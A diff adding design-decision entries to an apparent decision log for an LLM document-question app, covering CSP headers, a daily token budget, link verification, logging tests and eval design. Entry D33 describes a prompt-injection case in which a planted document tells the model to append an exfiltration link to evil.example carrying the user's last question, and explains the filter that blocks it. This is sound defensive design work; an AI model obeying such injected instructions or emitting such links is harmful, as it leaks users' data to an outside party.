@@ -306,3 +306,57 @@ Tests check every `TENANT_TABLES` entry, plus jobs, the outbox and the filesyste
 - multi-file upload queues;
 - dark mode;
 - a component library (plain Tailwind, per the plan).
+
+## D31. Web CSP: per-request nonce via `proxy.ts`, so every page renders dynamically
+
+`apps/web/src/proxy.ts` (Next 16's middleware) sets a strict CSP per request:
+- `script-src 'self' 'nonce-…' 'strict-dynamic'`
+- `img-src 'self' data:`, so no remote images
+- `connect-src` limited to the app and the API origin
+- `object-src 'none'`, `base-uri 'none'`, `frame-ancestors 'none'`
+
+It also sets `nosniff`, `Referrer-Policy: no-referrer`, a restrictive `Permissions-Policy`, and `COOP: same-origin`.
+
+Next only puts the nonce on its own inline scripts during dynamic rendering, so the root layout calls `connection()`. The cost is no static prerendering. Every page is a small client shell, so it hardly matters.
+
+The CSP is the **second** layer. The first is that no model or document text ever reaches the DOM as HTML (D24). `'unsafe-eval'` and inline styles are allowed in `next dev` only.
+
+## D32. A per-user daily token budget, enforced before any model call
+
+`llm_usage(user_id, day, input_tokens, output_tokens)` has tenant RLS like every other table and cascades on account deletion. Every model call reports its usage, including refused and failed ones, since those cost money too. Usage is added in the same transaction that saves the answer.
+
+Once today's total (UTC) reaches `LLM_DAILY_TOKEN_BUDGET` (default 400k, about 50–100 questions), the next question is answered with a fixed "daily limit reached" message **without calling the model**. That covers the cost-abuse risk from §6; the per-minute rate limit alone doesn't. Setting it to 0 disables the cap (the eval does this).
+
+The check happens before the call, so one in-flight question can overshoot by its own size. That's acceptable for a cost cap.
+
+## D33. Statements may only contain links that the cited quote contains
+
+An injected document can tell the model to write a perfectly well-cited statement with an extra link ("…, see https://evil.example/?d=<your last question>"). Its quote would verify. So verification also requires that every URL, bare domain (any TLD), `data:`/`javascript:`/`mailto:` scheme, or markdown link/image in a statement appears **inside one of that statement's verified quotes**, i.e. the document really says it. Otherwise the statement is dropped.
+
+What it doesn't flag: file names people cite (`handbook.md`), decimals (`3.5`, `v1.2`) and abbreviations (`e.g.`, `U.S.`). A known false positive is a missing space after a full stop (`office.Opens`), which costs at most one statement.
+
+The UI renders plain text anyway (D24). This keeps a lure from being shown at all.
+
+## D34. "Never log content" is tested end to end, not just reviewed
+
+`test/logging.test.ts` captures every log line at `trace` level through a full user lifecycle:
+- signup, uploads (including a broken PDF), ingestion;
+- an answered question, and a model error whose message contains document text;
+- a new version, a wrong-password login, document and account deletion.
+
+Unique sentinel strings are planted in the document and the question. The test asserts that no line contains them, the password, the session token or the email, and that the expected event lines (ingestion done or failed, answer verified, pipeline error, deletes) were logged, so the check isn't passing on an empty log. The logger writes through a swappable sink, so tests run silent and capture on demand.
+
+## D35. Eval: generated documents, two modes, results committed as-is
+
+- **Documents** are generated deterministically (`eval/generate.ts`) rather than downloaded:
+  - every expected answer is a planted fact at a known page, so scoring is exact;
+  - nothing third-party lands in the repo.
+
+  The plan also mentioned a real public-domain government PDF. It's left out because fetching files from the internet into the repo needs the owner's go-ahead. A real document would add messier layouts than the generator produces. This is the main gap in the eval.
+- **Modes:** without an API key, the eval still measures retrieval recall and the relevance gate. With a key it also scores claims, citations (doc/page/version), not-found precision and recall, and injection leaks.
+- **Reporting:** results are written to `eval/results/` and committed, including the failures.
+- **Parser thread:** the eval uses the compiled parser thread (`PARSE_THREAD_JS`), so it runs ingestion exactly as production does (see AI_LOG for why).
+
+First retrieval-only findings, deliberately not tuned away before being recorded:
+- **The gate is permissive.** It stops only clearly unrelated questions. Near-misses and even some off-topic questions reach the model, so the "not found" behaviour rests on the model plus verification. That is safe (an unverifiable claim can't be shown), but it costs tokens.
+- **A definition loses to table headers.** "How does the report define utilisation?" doesn't retrieve the glossary page, because 36 fleet-table chunks carry a "Utilisation" column header.
